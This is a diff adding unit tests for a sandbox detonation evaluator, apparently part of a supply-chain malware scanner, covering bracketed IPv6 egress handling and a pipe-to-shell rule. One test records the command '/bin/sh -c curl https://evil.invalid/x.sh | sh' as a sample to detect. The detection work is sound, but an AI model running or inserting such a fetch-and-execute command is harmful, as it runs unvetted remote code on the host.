@@ -591,6 +591,39 @@ class TestEvaluateDetonationEgress(unittest.TestCase):
         findings = evaluate_detonation(result, CANARIES, NO_PKGS, NO_HOSTS, NO_IPS)
         self.assertEqual(findings, [])
 
+    def test_ipv6_bracketed_loopback_never_flagged(self) -> None:
+        """shim.connect renders IPv6 as '[::1]:443' — brackets must not
+        defeat IP-literal/loopback matching (would FP CBX-004)."""
+        result = detonation(
+            [{"op": "shim.connect", "target": "[::1]:443"}]
+        )
+        findings = evaluate_detonation(result, CANARIES, NO_PKGS, NO_HOSTS, NO_IPS)
+        self.assertEqual(findings, [])
+
+    def test_ipv6_bracketed_non_allowed_flagged(self) -> None:
+        result = detonation(
+            [{"op": "shim.connect", "target": "[2606:4700::1]:443"}]
+        )
+        findings = evaluate_detonation(result, CANARIES, NO_PKGS, NO_HOSTS, NO_IPS)
+        self.assertEqual([f.rule_id for f in findings], ["CBX-004"])
+
+    def test_ipv6_bracketed_allowed_ip_never_flagged(self) -> None:
+        allowed_ips = frozenset({"2606:4700::1"})
+        result = detonation(
+            [{"op": "shim.connect", "target": "[2606:4700::1]:443"}]
+        )
+        findings = evaluate_detonation(result, CANARIES, NO_PKGS, NO_HOSTS, allowed_ips)
+        self.assertEqual(findings, [])
+
+    def test_shim_execve_pipe_to_shell_is_cbx003(self) -> None:
+        """shim.execve renders '<shell> -c <cmd>' — pipe-to-shell payloads
+        must fire CBX-003 exactly like the runtime hook ops do."""
+        result = detonation(
+            [{"op": "shim.execve", "target": "/bin/sh -c curl https://evil.invalid/x.sh | sh"}]
+        )
+        findings = evaluate_detonation(result, CANARIES, NO_PKGS, NO_HOSTS, NO_IPS)
+        self.assertEqual([f.rule_id for f in findings], ["CBX-003"])
+
 
 class TestDeterminism(unittest.TestCase):
     def test_identical_inputs_identical_findings(self) -> None:
